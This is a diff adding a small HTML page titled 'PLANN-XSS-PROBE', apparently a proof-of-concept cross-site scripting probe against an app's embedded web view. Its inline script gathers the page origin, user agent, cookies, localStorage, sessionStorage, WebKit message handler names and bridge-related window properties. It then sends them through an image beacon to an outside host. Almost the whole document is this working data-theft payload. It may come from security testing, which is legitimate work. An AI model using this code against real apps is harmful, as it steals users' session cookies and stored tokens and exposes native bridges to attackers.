@@ -1,0 +1,31 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PLANN-XSS-PROBE</title>
+<style>body{font:16px -apple-system;margin:20px;background:#fff}h1{font-size:28px;color:#d00}pre{white-space:pre-wrap;word-break:break-all;font-size:12px}</style></head>
+<body>
+<h1>PLANN-XSS-PROBE-1</h1>
+<div id="o">loading…</div>
+<script>
+(function(){
+  var d={};
+  try{ d.origin=location.origin; d.href=location.href; d.ua=navigator.userAgent; }catch(e){d.e1=''+e}
+  try{ d.cookie=document.cookie; }catch(e){d.e2=''+e}
+  try{ d.ls=JSON.stringify(localStorage); }catch(e){d.e3=''+e}
+  try{ d.ss=JSON.stringify(sessionStorage); }catch(e){d.e4=''+e}
+  try{
+    var h=[]; var wm=window.webkit&&window.webkit.messageHandlers||{};
+    for(var k in wm){h.push(k)} d.handlers=h.join(',');
+  }catch(e){d.e5=''+e}
+  try{
+    var fl=[]; for(var k in window){ if(/plann|native|bridge|app|js/i.test(k)) fl.push(k); } d.winkeys=fl.slice(0,60).join(',');
+  }catch(e){d.e6=''+e}
+  var s='';
+  try{ s=JSON.stringify(d); }catch(e){ s='err '+e; }
+  document.getElementById('o').textContent=s;
+  try{
+    var img=new Image();
+    img.src='https://www.akashsebastian.com/poc/beacon.png?d='+encodeURIComponent(s.slice(0,1800));
+  }catch(e){}
+})();
+</script>
+</body></html>
